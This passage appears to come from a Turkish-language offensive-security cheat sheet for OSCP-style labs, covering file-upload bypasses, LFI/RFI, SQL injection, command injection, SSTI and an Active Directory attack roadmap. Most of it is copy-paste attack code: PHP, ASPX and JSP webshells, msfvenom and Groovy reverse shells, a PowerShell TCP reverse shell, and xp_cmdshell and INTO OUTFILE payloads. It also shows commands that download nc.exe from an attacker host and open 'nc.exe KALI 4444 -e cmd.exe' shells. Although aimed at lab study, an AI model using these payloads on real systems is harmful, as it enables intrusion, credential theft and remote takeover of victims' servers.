+- Brute yerine ONCE: anonim erisim, default creds, bulunan cred reuse. Brute en son care.
+- Spray yaparken **cok parola/tek kullanici** yerine **tek parola/cok kullanici** tercih et (lockout'tan kacinir): `nxc smb HEDEF -u users.txt -p 'Tek_Parola!' --continue-on-success`.
+- RDP/SMB brute cok yavas ve gurultulu; sinavda zamanini yer. Wordlist'i kucult, kullanici adini daralt.
+</script>
+
+<script type="text/markdown" data-id="fh-web-upload" data-group="foothold" data-title="Dosya Yükleme Bypass → Webshell" data-difficulty="Ref" data-tags="file upload, webshell, aspx, asp, php, jsp, war, tomcat, jenkins, iis, bypass, extension, content-type" data-summary="Yukleme filtrelerini atlat, webshell at, RCE al — IIS/aspx, PHP, Tomcat WAR, Jenkins.">
+Bir web uygulaması dosya yüklemene izin veriyorsa (avatar, belge, CV, tema, eklenti), amaç sunucunun **çalıştırabileceği** bir uzantı (`.php`, `.aspx`, `.jsp`, `.war`) yükleyip ona tarayıcıdan ulaşmaktır. Filtre varsa aşağıdaki bypass sırasını dene. Bu, dosya yükleme bulunan tüm PG web kutularının (Authby, Craft, Shenzi, Sams, Monster) ortak girişidir.
+
+## Adim 1 — Once teknolojiyi tespit et (hangi webshell?)
+Hangi dil çalıştırılabilir, onu bilmeden uzantı seçemezsin.
+```bash
+whatweb http://HEDEF/
+curl -sI http://HEDEF/        # Server: header'a bak (Microsoft-IIS -> aspx, Apache -> php, ...)
+nmap -sV -p 80,443,8080,8443,4443 HEDEF
+```
+| Server header | Çalışır uzantı | Yükleyeceğin shell |
+| --- | --- | --- |
+| Microsoft-IIS / ASP.NET | `.aspx`, `.asp`, `.ashx` | aspx cmd webshell |
+| Apache + PHP | `.php`, `.phtml`, `.php5` | php tek satır webshell |
+| Apache Tomcat / Coyote | `.jsp`, `.war` | jsp webshell veya WAR |
+| Jetty / Jenkins | (yükleme yok) | Script Console Groovy |
+> tip: Uzantı çalışmazsa kaynağı (`text/plain` olarak) gösteriliyordur — yani o uzantı parse edilmiyor. Başka uzantı dene.
+
+## Adim 2 — Filtre yoksa: dogrudan webshell yukle
+**PHP tek satır webshell** (en kısa, kopyala-yapıştır):
+```php
+<?php system($_GET['c']); ?>
+```
+Dosyaya yaz ve yükle:
+```bash
+echo '<?php system($_GET["c"]); ?>' > sh.php
+# upload formundan sh.php yukle, sonra:
+curl "http://HEDEF/uploads/sh.php?c=whoami"
+curl "http://HEDEF/uploads/sh.php?c=powershell+-c+iwr+http://KALI/nc.exe+-o+C:\Windows\Temp\nc.exe"
+```
+Hazır PHP backdoor (Kali'de gömülü, Authby kutusunda kullanılır):
+```bash
+cp /usr/share/webshells/php/simple-backdoor.php sh.php
+# kullanim: http://HEDEF/uploads/sh.php?cmd=whoami
+```
+
+## Adim 3 — ASPX / ASP webshell (IIS hedefleri)
+Klasik ASPX webshell kaynağında server-side `runat=server` script bloğu bulunur; onu buraya **literal koymuyoruz** (HTML parse'ı bozar). Bunun yerine msfvenom ile temiz üret:
+```bash
+# aspx cmd-exec / reverse shell webshell URET (script tag sorunu olmadan)
+msfvenom -p windows/shell_reverse_tcp LHOST=KALI LPORT=4444 -f aspx -o shell.aspx
+```
+Kali'de dinle, yüklenen `shell.aspx`'e tarayıcıdan gir; shell düşer:
+```bash
+nc -lvnp 4444
+# tarayici/curl:
+curl http://HEDEF/uploads/shell.aspx
+```
+Sadece komut çalıştıran, script-tag içermeyen `<% %>` formu da işe yarar (literal kopyalanabilir):
+```text
+<%@ Page Language="C#" %>
+<% System.Diagnostics.Process.Start("cmd.exe","/c "+Request["c"]); %>
+```
+> note: `.asp` (klasik) hedeflerde JScript/VBScript `<% %>` formu kullan; msfvenom `-f asp` de üretir: `msfvenom -p windows/shell_reverse_tcp LHOST=KALI LPORT=4444 -f asp -o shell.asp`.
+
+## Adim 4 — Filtre VARSA: uzanti bypass teknikleri
+Sunucu uzantıya bakıyorsa şu listeyi sırayla dene (en çok işe yarayan üstte):
+```text
+sh.phtml   sh.php5   sh.php4   sh.php3   sh.pht   sh.phar     (PHP alternatif uzantilar)
+sh.asp;.jpg   sh.aspx;.jpg                                    (IIS noktali-virgul/eski parse)
+sh.php.jpg   sh.php.png   sh.jpg.php                          (double extension)
+sh.pHp   sh.PhP   sh.AspX                                     (buyuk/kucuk harf karisik)
+sh.php%00.jpg   sh.php\x00.jpg                                (null byte — eski PHP < 5.3.4)
+sh.php.   sh.php:::$DATA   sh.php ::: (trailing dot/space, NTFS ADS)
+```
+> tip: IIS'te `web.config` yükleyebilirsen kod çalıştırabilirsin (bazı sürümlerde `.config` doğrudan parse edilir). `.htaccess` yükleyebilirsen Apache'de `AddType application/x-httpd-php .jpg` yazıp `.jpg`'yi PHP olarak çalıştırırsın.
+
+## Adim 5 — Content-Type / magic byte spoof
+Sunucu MIME tipine bakıyorsa Burp'te isteği yakala, `Content-Type` başlığını değiştir:
+```text
+Content-Type: image/png      (sh.php gonderirken bile image/png yaz)
+Content-Type: image/jpeg
+```
+Sunucu magic byte (dosya imzası) kontrol ediyorsa başına gerçek resim sihirli baytı ekle:
+```bash
+# GIF imzasini basa koy, sonra php kodu — sunucu "gecerli resim" sanir
+printf 'GIF89a\n<?php system($_GET["c"]); ?>' > sh.php
+# PNG imzasi alternatifi:
+printf '\x89PNG\r\n\x1a\n<?php system($_GET["c"]); ?>' > sh.png.php
+```
+curl ile content-type spoof'lu yükleme:
+```bash
+curl -F "file=@sh.php;type=image/png" http://HEDEF/upload.php
+```
+
+## Adim 6 — Tomcat: WAR ile deploy
+Tomcat Manager'a erişimin varsa (varsayılan `tomcat:tomcat`, `admin:admin`, `tomcat:s3cret`) WAR yükle:
+```bash
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=KALI LPORT=4444 -f war -o shell.war
+# Manager arayuzunden shell.war yukle, sonra:
+curl http://HEDEF:8080/shell/
+```
+Komut satırından deploy (Manager text API):
+```bash
+curl -u tomcat:tomcat -T shell.war "http://HEDEF:8080/manager/text/deploy?path=/shell"
+curl http://HEDEF:8080/shell/      # tetikle -> nc -lvnp 4444 yakalar
+```
+Kimlik bilgisi brute force:
+```bash
+hydra -L users.txt -P pass.txt -f HEDEF http-get /manager/html
+# veya metasploit: auxiliary/scanner/http/tomcat_mgr_login
+```
+Script tag içermeyen JSP webshell (literal kopyalanabilir):
+```text
+<%@ page import="java.util.*,java.io.*" %>
+<% Process p = Runtime.getRuntime().exec(request.getParameter("c")); BufferedReader r = new BufferedReader(new InputStreamReader(p.getInputStream())); String l; while((l=r.readLine())!=null){ out.println(l); } %>
+```
+
+## Adim 7 — Jenkins: Script Console (Groovy) reverse shell
+Jenkins'te `/script` console'a erişimin varsa (anonim ya da zayıf cred) doğrudan Groovy çalıştır:
+```text
+http://HEDEF:8080/script
+```
+Groovy reverse shell (Windows):
+```text
+String host="KALI"; int port=4444; String cmd="cmd.exe"; Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start(); Socket s=new Socket(host,port); InputStream pi=p.getInputStream(),pe=p.getErrorStream(),si=s.getInputStream(); OutputStream po=p.getOutputStream(),so=s.getOutputStream(); while(!s.isClosed()){ while(pi.available()>0)so.write(pi.read()); while(pe.available()>0)so.write(pe.read()); while(si.available()>0)po.write(si.read()); so.flush(); po.flush(); Thread.sleep(50); try{ p.exitValue(); break; }catch(Exception e){} }; p.destroy(); s.close();
+```
+> win: Yüklenen webshell `whoami` çıktısı verdi ya da reverse shell düştü — IIS'te genelde `iis apppool\...`, Tomcat'te servis hesabı, PHP'de düşük kullanıcı gelir. Buradan **SeImpersonate (Potato)** veya servis/kernel privesc senaryolarına geç.
+
+## Sorun Giderme
+- Yüklendi ama 404 → yükleme dizinini bul: `/uploads/`, `/files/`, `/images/`, `/tmp/`; cevaptaki path'e veya `gobuster dir` ile keşfet.
+- Yüklendi, 200 ama kod çalışmıyor (kaynak görünüyor) → o uzantı parse edilmiyor; Adım 4'teki listeden başka uzantı dene.
+- Reverse shell düşmüyor → önce `?c=whoami` ile RCE'yi doğrula, sonra `certutil -urlcache -f http://KALI/nc.exe nc.exe` ile nc indir, `nc.exe KALI 4444 -e cmd.exe` çalıştır.
+- WAF varsa Content-Type + double extension + büyük/küçük harf karışımını birlikte dene.
+</script>
+
+<script type="text/markdown" data-id="fh-web-lfi" data-group="foothold" data-title="LFI / Path Traversal → RCE & Kimlik Bilgisi" data-difficulty="Ref" data-tags="lfi, rfi, path traversal, directory traversal, log poisoning, php wrapper, php filter, argus dvr, config, win.ini" data-summary="LFI/traversal ile config/parola oku, log poisoning ile RCE — Argus DVR tarzi.">
+`page=`, `file=`, `lang=`, `template=`, `path=`, `download=`, `view=` gibi bir parametre dosya yolu alıyorsa LFI/Path Traversal olabilir. Önce dosya okuma (config/parola), sonra mümkünse RCE (log poisoning / wrapper). DVR4 (Argus Surveillance DVR) kutusu birebir bu vektördür.
+
+## Adim 1 — Tespit (traversal payload listesi)
+Önce bilinen bir Windows dosyasını okumayı dene:
+```bash
+curl "http://HEDEF/index.php?page=../../../../../../windows/win.ini"
+curl "http://HEDEF/index.php?page=..\\..\\..\\..\\windows\\win.ini"
+curl "http://HEDEF/index.php?page=C:\\windows\\win.ini"
+```
+Filtre varsa bypass varyantları:
+```text
+....//....//....//windows/win.ini          (nested — strip sonrasi ../ kalir)
+..%2f..%2f..%2fwindows%2fwin.ini           (URL encode)
+..%252f..%252f..%252f                       (double URL encode)
+..%c0%af..%c0%af                            (overlong UTF-8)
+%2e%2e%2f%2e%2e%2f                          (encoded dots+slash)
+../../../windows/win.ini%00                 (null byte — eski PHP)
+```
+> tip: `win.ini` okunuyorsa LFI doğrulandı. Path uzunluğunu artırmak zarar vermez; `../` sayısını 8-10'a kadar çıkar.
+
+## Adim 2 — Windows hassas dosya hedefleri (oku, parola/cred ara)
+```text
+C:\windows\win.ini
+C:\windows\System32\drivers\etc\hosts
+C:\inetpub\wwwroot\web.config                    (connection string, parola)
+C:\xampp\apache\conf\httpd.conf
+C:\xampp\php\php.ini
+C:\Windows\Panther\Unattend.xml                  (base64 admin parolasi)
+C:\Windows\Panther\Unattended.xml
+C:\Windows\System32\sysprep\sysprep.xml
+C:\Users\<USER>\.ssh\id_rsa                        (SSH ozel anahtar)
+C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+C:\ProgramData\...\config.ini                     (uygulama parolalari)
+C:\apache\logs\access.log                         (log poisoning icin)
+C:\xampp\apache\logs\access.log
+```
+unattend.xml'den parola çek ve çöz:
+```bash
+curl -s "http://HEDEF/index.php?page=../../../../windows/panther/unattend.xml"
+echo 'BASE64STRING' | base64 -d        # cikan parola
+```
+
+## Adim 3 — php://filter ile KAYNAK KODU oku (PHP hedefleri)
+PHP dosyasını çalıştırmadan, base64 olarak kaynağını çek (içindeki DB parolalarını gör):
+```bash
+curl "http://HEDEF/index.php?page=php://filter/convert.base64-encode/resource=config.php"
+# cikan base64'u coz:
+curl -s "http://HEDEF/index.php?page=php://filter/convert.base64-encode/resource=index" | base64 -d
+```
+İç içe filtre (bazı sürümlerde gerekir):
+```text
+php://filter/read=convert.base64-encode/resource=config.php
+```
+
+## Adim 4 — LFI → RCE: php wrapper'lar
+`allow_url_include=On` ise `data://` ve `php://input` ile doğrudan kod çalıştır:
+```bash
+# data:// wrapper
+curl "http://HEDEF/index.php?page=data://text/plain,<?php system(\$_GET['c']);?>&c=whoami"
+# base64'lu data://
+curl "http://HEDEF/index.php?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8+&c=whoami"
+# php://input (POST body'de kod)
+curl -s "http://HEDEF/index.php?page=php://input" --data "<?php system('whoami'); ?>"
+```
+> note: `data://` ve `http://` include için `allow_url_include=On` gerekir. `php://input` ve `php://filter` ise sadece `allow_url_fopen` kapalıyken bile çoğu kez çalışır.
+
+## Adim 5 — LFI → RCE: Log Poisoning
+include edilen bir log dosyasına PHP kodu zerk et, sonra logu include et.
+1. User-Agent'a PHP kodu yaz (Apache access.log'a düşer):
+```bash
+curl -s "http://HEDEF/" -A "<?php system(\$_GET['c']); ?>"
+```
+2. Logu LFI ile include edip komut çalıştır:
+```bash
+curl "http://HEDEF/index.php?page=../../../../xampp/apache/logs/access.log&c=whoami"
+curl "http://HEDEF/index.php?page=C:\\xampp\\apache\\logs\\access.log&c=powershell+-c+iwr+http://KALI/r.ps1|iex"
+```
+Log yolları (deneme sırası):
+```text
+C:\xampp\apache\logs\access.log
+C:\apache\logs\access.log
+C:\inetpub\logs\LogFiles\W3SVC1\*.log
+C:\Windows\System32\LogFiles\...
+```
+> tip: SMTP/mail log, FTP log, ya da PHP session dosyası (`C:\Windows\Temp\sess_<ID>`) da poison edilebilir. Session poisoning: bir form alanını (ör. username) PHP koduyla doldur, sonra `sess_<PHPSESSID>` dosyasını include et.
+
+## Adim 6 — Argus Surveillance DVR traversal (DVR4 kutusu birebir)
+Argus Surveillance DVR 4.0.0.0 (port 8080), CVE-2022-25012 — `WEBACCOUNT.CGI` `RESULTPAGE` parametresinde traversal:
+```bash
+curl "http://HEDEF:8080/WEBACCOUNT.CGI?OkBtn=++Ok++&RESULTPAGE=../../../../../../../../ProgramData/PY_Software/Argus%20Surveillance%20DVR/DVRParams.ini&USEREDIT=1&USERID=admin&PASSWORD=x"
+```
+Çıkan `DVRParams.ini` zayıf şifreli Administrator parolasını içerir; public Python PoC ile çöz (`14WatchD0g$` çıkar). Aynı LFI ile SSH anahtarı da oku:
+```bash
+curl "http://HEDEF:8080/WEBACCOUNT.CGI?...&RESULTPAGE=../../../../../../../../Users/Viewer/.ssh/id_rsa&..."
+chmod 600 id_rsa && ssh -i id_rsa Viewer@HEDEF
+```
+
+## Adim 7 — RFI (Remote File Inclusion)
+`allow_url_include=On` ise uzak dosya include edip RCE al:
+```bash
+# Kali'de payload sun
+echo '<?php system($_GET["c"]); ?>' > rfi.txt
+python3 -m http.server 80
+# hedefte include et
+curl "http://HEDEF/index.php?page=http://KALI/rfi.txt&c=whoami"
+curl "http://HEDEF/index.php?page=http://KALI/rfi.txt%00"
+```
+> win: `whoami` çıktısı geldi — LFI/RFI artık RCE'ye döndü. `certutil -urlcache -f http://KALI/nc.exe nc.exe` ile nc indir, reverse shell düşür (`nc.exe KALI 4444 -e cmd.exe`), sonra privesc senaryolarına geç.
+
+## Sorun Giderme
+- Dosya okunmuyor → traversal derinliğini artır, encoding varyantlarını (Adım 1) dene.
+- Sadece okuma var, RCE yok → log poisoning veya `php://filter` ile config parolası çekip o cred'le evil-winrm/SSH dene.
+- `.php` ekleniyor sona → null byte (`%00`) eski PHP'de keser; yeni PHP'de `php://filter`/`data://` kullan.
+- Argus parolası çözülmüyor → PoC'un `DVRParams.ini`'deki tam string'i aldığından emin ol (`PASSWORD=` satırı).
+</script>
+
+<script type="text/markdown" data-id="fh-web-sqli" data-group="foothold" data-title="SQL Injection → Shell (xp_cmdshell, INTO OUTFILE)" data-difficulty="Ref" data-tags="sqli, sql injection, mssql, xp_cmdshell, mysql, into outfile, sqlmap, os-shell, auth bypass, union" data-summary="SQLi → komut calistirma: MSSQL xp_cmdshell, MySQL INTO OUTFILE webshell, sqlmap os-shell.">
+SQL injection'da asıl hedef veri çekmek değil, **komut çalıştırmaktır**. MSSQL'de `xp_cmdshell`, MySQL'de `INTO OUTFILE` ile webshell yazma kullanılır. Squid ve MedJed kutuları birebir `INTO OUTFILE` ile webshell yazar.
+
+## Adim 1 — Tespit ve auth bypass
+Login formunda klasik bypass payload'ları:
+```sql
+' OR '1'='1
+' OR 1=1-- -
+admin'-- -
+admin' #
+' OR 1=1 LIMIT 1-- -
+') OR ('1'='1
+```
+URL parametresinde tespit:
+```bash
+curl "http://HEDEF/item.php?id=1'"          # hata -> SQLi olabilir
+curl "http://HEDEF/item.php?id=1 AND 1=1"   # normal
+curl "http://HEDEF/item.php?id=1 AND 1=2"   # farkli -> blind
+```
+DBMS'i belirle:
+```sql
+@@version            -- MSSQL & MySQL
+version()            -- MySQL/Postgres
+SELECT @@version     -- MSSQL: "Microsoft SQL Server", MySQL: "5.x"
+```
+
+## Adim 2 — UNION ile veri çek (kısa)
+Önce sütun sayısı:
+```sql
+' ORDER BY 1-- -      (artirarak hata verene kadar)
+' UNION SELECT NULL-- -
+' UNION SELECT NULL,NULL,NULL-- -
+```
+Veri çekme:
+```sql
+' UNION SELECT 1,@@version,3-- -
+' UNION SELECT 1,table_name,3 FROM information_schema.tables-- -
+' UNION SELECT 1,concat(user,0x3a,password),3 FROM users-- -
+```
+
+## Adim 3 — MSSQL: xp_cmdshell ile RCE
+Asıl olay bu. `xp_cmdshell` kapalıysa stacked query ile aç (MSSQL `;` destekler):
+```sql
+'; EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;-- -
+'; EXEC xp_cmdshell 'whoami';-- -
+```
+Tam komut bloğu (sırayla):
+```sql
+EXEC sp_configure 'show advanced options', 1;
+RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1;
+RECONFIGURE;
+EXEC xp_cmdshell 'whoami';
+EXEC xp_cmdshell 'certutil -urlcache -f http://KALI/nc.exe C:\Windows\Temp\nc.exe';
+EXEC xp_cmdshell 'C:\Windows\Temp\nc.exe KALI 4444 -e cmd.exe';
+```
+URL içinden tek satır (URL-encode'a dikkat):
+```bash
+curl "http://HEDEF/item.php?id=1;EXEC+sp_configure+'xp_cmdshell',1;RECONFIGURE;EXEC+xp_cmdshell+'whoami'--+-"
+```
+> tip: Web app'ten erişemiyorsan ama MSSQL portu (1433) açıksa: `impacket-mssqlclient KULLANICI:PAROLA@HEDEF` veya `-windows-auth` ile bağlan, içeride `enable_xp_cmdshell` yaz, `xp_cmdshell whoami` çalıştır.
+
+## Adim 4 — MySQL: INTO OUTFILE ile webshell yaz (Squid/MedJed)
+Web root'a PHP webshell yaz, sonra tarayıcıdan çalıştır:
+```sql
+' UNION SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE 'C:/inetpub/wwwroot/sh.php'-- -
+' UNION SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE 'C:/xampp/htdocs/sh.php'-- -
+' UNION SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE 'C:/wamp/www/shell.php'-- -
+```
+Squid kutusu MySQL root/blank ile birebir:
+```sql
+SELECT '<?php system($_GET["cmd"]); ?>' INTO OUTFILE 'C:/wamp/www/shell.php';
+```
+MedJed (port 33033, slug parametresi):
+```sql
+' UNION SELECT ("<?php echo passthru($_GET['cmd']);") INTO OUTFILE 'C:/xampp/htdocs/cmd.php' -- -'
+```
+Sonra webshell'i tetikle:
+```bash
+curl "http://HEDEF/sh.php?cmd=whoami"
+curl "http://HEDEF/sh.php?cmd=certutil+-urlcache+-f+http://KALI/nc.exe+nc.exe"
+```
+> warn: `INTO OUTFILE` için MySQL `secure_file_priv` boş ('') olmalı. Kontrol: `SELECT @@secure_file_priv;`. Eğer bir dizine sabitlenmişse sadece o dizine yazabilirsin; `NULL` ise OUTFILE tamamen kapalıdır.
+
+## Adim 5 — sqlmap ile otomatik (os-shell / os-cmd)
+URL ya da yakalanmış istek (request.txt) ile:
+```bash
+sqlmap -u "http://HEDEF/item.php?id=1" --batch --dbms=mssql
+sqlmap -r request.txt --batch --level=5 --risk=3
+```
+Komut çalıştırma:
+```bash
+sqlmap -u "http://HEDEF/item.php?id=1" --os-cmd="whoami" --batch
+sqlmap -u "http://HEDEF/item.php?id=1" --os-shell --batch        # interaktif shell
+sqlmap -u "http://HEDEF/item.php?id=1" --os-pwn --batch          # meterpreter/vnc
+```
+İnce ayar bayrakları:
+```bash
+--technique=BEUST        # B=boolean E=error U=union S=stacked T=time
+--dbms=mysql             # tahmini kapat, hizlandir
+--dbms=mssql --os-cmd="powershell -c iwr http://KALI/nc.exe -o nc.exe"
+-p id                    # hangi parametre
+--data="user=a&pass=b"   # POST
+--cookie="PHPSESSID=..."
+--threads=5 --random-agent
+```
+> win: `xp_cmdshell 'whoami'` veya webshell'den `whoami` çıktısı geldi. MSSQL servis hesabı genelde `nt service\mssql$...` ve **SeImpersonatePrivilege açık** gelir — doğrudan Potato (S1) ile SYSTEM'e geç. MySQL webshell'inde düşük kullanıcı gelir, oradan servis/kernel privesc'e bak.
+
+## Sorun Giderme
+- `xp_cmdshell` RECONFIGURE hatası → önce `show advanced options` aç, her iki RECONFIGURE'u da çalıştır; `sysadmin` rolü gerekir (`SELECT IS_SRVROLEMEMBER('sysadmin')`).
+- INTO OUTFILE "Errcode 13 / permission denied" → web root yolu yanlış ya da yazma yetkisi yok; `web.config`/`httpd.conf` okuyup gerçek path'i bul.
+- INTO OUTFILE çalışmıyor → `secure_file_priv` ayarlı; `FILE` privilege var mı bak (`SELECT * FROM mysql.user`).
+- Stacked query çalışmıyor → web katmanı tek query'ye izin veriyor olabilir; o zaman UNION + `INTO OUTFILE` (MySQL) ya da error-based dene.
+</script>
+
+<script type="text/markdown" data-id="fh-web-cmdi" data-group="foothold" data-title="Komut Enjeksiyonu & SSTI → Shell" data-difficulty="Ref" data-tags="command injection, os command injection, ssti, template injection, ampersand, pipe, rce, ping, dns" data-summary="Parametrelerde komut enjeksiyonu ve template injection ile RCE.">
+Uygulama bir parametreyi sistem komutuna geçiriyorsa (ping aracı, DNS lookup, dosya dönüştürücü, traceroute), araya kendi komutunu sokabilirsin. Template motoru kullanıcı girdisini render ediyorsa SSTI ile RCE alırsın. İkisi de doğrudan komut çalıştırmaya götürür.
+
+## Adim 1 — Tespit: enjeksiyon operatörleri (Windows)
+`ip`, `host`, `ping`, `domain`, `cmd`, `file`, `name`, `url` gibi parametrelere komut zincirleme operatörü ekle:
+```text
+& whoami            (ikinci komutu da calistirir)
+&& whoami           (ilki basariliysa)
+| whoami            (cikti pipe)
+|| whoami           (ilki basarisizsa)
+%0a whoami          (newline — URL encode'lu)
+& whoami &          (sandwich — guvenli)
+`whoami`            (bazi backend'lerde)
+$(whoami)
+```
+Tipik zafiyetli istek (ping aracı):
+```bash
+curl "http://HEDEF/ping.php?ip=127.0.0.1"
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26whoami"           # & whoami
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26%26whoami"        # && whoami
+curl "http://HEDEF/ping.php?ip=127.0.0.1|whoami"
+```
+
+## Adim 2 — Blind tespit (çıktı dönmüyorsa)
+Çıktı sayfada görünmüyorsa out-of-band / zaman tabanlı doğrula.
+DNS/HTTP callback (en güvenilir):
+```bash
+# Kali'de dinle
+sudo tcpdump -i tun0 icmp           # ICMP icin
+python3 -m http.server 80           # HTTP callback icin
+# hedefe gonder:
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26nslookup+KALI"
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26ping+-n+1+KALI"
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26certutil+-urlcache+-f+http://KALI/x+x"
+```
+Zaman tabanlı (callback yoksa):
+```bash
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26ping+-n+10+127.0.0.1"   # 10sn gecikme = enjeksiyon var
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26timeout+/t+10"
+```
+> tip: Boşluklar filtreliyse `%09` (tab), `${IFS}` (linux), `,` (Windows `ping,-n,1,KALI` bazı bağlamlarda), ya da `set` değişkenleri dene. `&` filtreliyse `|`, `%0a`, newline encode varyantlarını sırayla geç.
+
+## Adim 3 — RCE'yi reverse shell'e yükselt
+RCE doğrulandıktan sonra nc indir + reverse shell:
+```bash
+# 1) Kali'de nc.exe sun + dinle
+python3 -m http.server 80
+nc -lvnp 4444
+# 2) hedefte nc indir
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26certutil+-urlcache+-f+http://KALI/nc.exe+C:\Windows\Temp\nc.exe"
+# 3) reverse shell calistir
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26C:\Windows\Temp\nc.exe+KALI+4444+-e+cmd.exe"
+```
+PowerShell tek satır reverse shell (nc indirmeden):
+```powershell
+powershell -nop -c "$c=New-Object Net.Sockets.TCPClient('KALI',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=([text.encoding]::ASCII).GetBytes($r+'PS '+(pwd).Path+'> ');$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()"
+```
+Bunu base64'leyip enjekte et (boşluk/karakter sorunu yaşamamak için):
+```bash
+# Kali'de UTF-16LE base64 uret
+echo -n "IEX(New-Object Net.WebClient).DownloadString('http://KALI/r.ps1')" | iconv -t UTF-16LE | base64 -w0
+# hedefte:
+curl "http://HEDEF/ping.php?ip=127.0.0.1%26powershell+-enc+BASE64BURADA"
+```
+
+## Adim 4 — SSTI (Server-Side Template Injection)
+Girdi şablona render ediliyorsa (hata mesajı, isim, arama) önce matematik testi:
+```text
+{{7*7}}        -> 49 donerse Jinja2/Twig/Nunjucks
+${7*7}         -> 49 donerse Freemarker/Velocity/JSP EL
+#{7*7}         -> Ruby ERB benzeri
+{{7*'7'}}      -> 7777777 (Jinja2) / 49 (Twig) ayrim icin
+<%= 7*7 %>     -> ERB/JSP
+```
+Hangi motor olduğunu doğruladıktan sonra RCE payload'ı:
+```text
+# Jinja2 (Python/Flask)
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('whoami').read() }}
+{{ cycler.__init__.__globals__.os.popen('whoami').read() }}
+
+# Twig (PHP)
+{{ ['whoami']|filter('system') }}
+{{ _self.env.registerUndefinedFilterCallback('system') }}{{ _self.env.getFilter('whoami') }}
+
+# Freemarker (Java)
+${ "freemarker.template.utility.Execute"?new()("whoami") }
+```
+curl ile:
+```bash
+curl "http://HEDEF/?name={{7*7}}"
+curl -G "http://HEDEF/page" --data-urlencode "q={{ cycler.__init__.__globals__.os.popen('whoami').read() }}"
+```
+> tip: SSTI motorunu hızlı ayırmak için tepeden aşağı dene: `{{7*7}}` → `${7*7}` → `<%= 7*7 %>`. Otomatik: `tplmap -u "http://HEDEF/?name=*"` veya `--os-shell` bayrağıyla.
+
+## Adim 5 — Out-of-band ve filtre atlatma notları
+- Komut filtreleniyorsa ortam değişkeni ile parçala: Windows `%CD:~0,1%` gibi substring oyunları, ya da `c^m^d` (caret kaçış).
+- `whoami` engelliyse `set` (env), `dir`, `ver` ile RCE'yi yine doğrularsın.
+- Çıktı yoksa her zaman DNS exfil: `nslookup %USERNAME%.KALI` ile veri sızdır.
+> win: `whoami` cevabı geldi ya da reverse shell düştü — web servis hesabı (IIS app pool / xampp) genelde **SeImpersonate açık** gelir, Potato (S1) ile SYSTEM'e geç; değilse standart enumeration + servis/kernel privesc senaryolarına dön.
+
+## Sorun Giderme
+- `&` URL'de işe yaramıyor → `%26` olarak encode et (tarayıcı/curl onu parametre ayırıcı sanıyor olabilir).
+- Hiç callback yok → portu/protokolü değiştir (DNS 53 çoğu firewall'dan geçer, HTTP 80/443 dene).
+- SSTI matematik çalışıyor ama RCE payload patlıyor → motor yanlış tespit edilmiş; `{{7*'7'}}` ile Jinja2/Twig ayrımını netleştir.
+- PowerShell `-enc` çalışmıyor → base64'ü **UTF-16LE** ürettiğinden emin ol (`iconv -t UTF-16LE`), `-w0` ile satır kaymasını engelle.
+</script>
+
+<script type="text/markdown" data-id="ad-method" data-group="ad" data-title="AD Saldırı Metodolojisi & Akış" data-difficulty="Ref" data-tags="active directory, methodology, akış, domain, kerberos, ntlm, credential, domain admin, flow" data-summary="Foothold yokluğundan Domain Admin'e: AD kill-chain ve karar akışı.">
+> info: **Bu blok ne işe yarar?** Active Directory bir lab'da (Proving Grounds, HTB, OSCP AD set) elinde **hiçbir kimlik bilgisi yokken** başlayıp **Domain Admin / DCSync** noktasına kadar giden yol haritasıdır. Sıkıştığında "elimde ne var → sonraki adım ne" diye buraya bak. Her tekniğin detayı kendi bloğunda; bu blok haritadır.
+
+## AD kill-chain (büyük resim)
+1. **Recon** → portlar, DC tespiti (`nmap -p 88,135,139,389,445,464,636,3268,5985`), domain adı, hostname.
+2. **Initial creds yok** → null SMB/LDAP, RID brute, `kerbrute userenum`, AS-REP roast (pre-auth gerektirmez).
+3. **Initial creds var** → BloodHound topla, share/SPN/group envanteri çıkar.
+4. **Roast / Spray / ACL** → Kerberoast, AS-REP, password spray, ACL abuse (GenericWrite/GenericAll/WriteDACL).
+5. **Lateral** → `evil-winrm`, `psexec`, `wmiexec`, pass-the-hash / pass-the-ticket ile başka host/user'a geç.
+6. **Privesc (yerel)** → SeImpersonate (Potato), SeBackup/SeRestore, gMSA, LAPS okuma.
+7. **Domain Admin** → RBCD, silver/golden ticket, GPO abuse, sonra **DCSync** ile tüm hash'leri al.
+8. **Persistence / proof** → golden ticket, admin hash ile `evil-winrm -H`, flag oku.
+
+## Temel kavramlar (ezberle)
+| Kavram | Ne demek | Pratik karşılığı |
+|---|---|---|
+| NTLM hash | Parolanın NT hash'i (32 hex) | `evil-winrm -H`, psexec `-hashes`, PtH |
+| Kerberos TGT | Ticket Granting Ticket (kimlik) | `getTGT.py`, `KRB5CCNAME` |
+| Kerberos TGS | Servise erişim bileti | Kerberoast `$krb5tgs$`, silver ticket |
+| SPN | Service Principal Name | Kerberoast hedefi (`MSSQLSvc/...`) |
+| ccache | Kerberos bilet dosyası | `export KRB5CCNAME=ticket.ccache` |
+| Pass-the-Hash | NT hash ile auth (parola gerekmez) | `psexec -hashes :NT`, `evil-winrm -H` |
+| Pass-the-Ticket | ccache/TGT ile auth | `psexec -k -no-pass` |
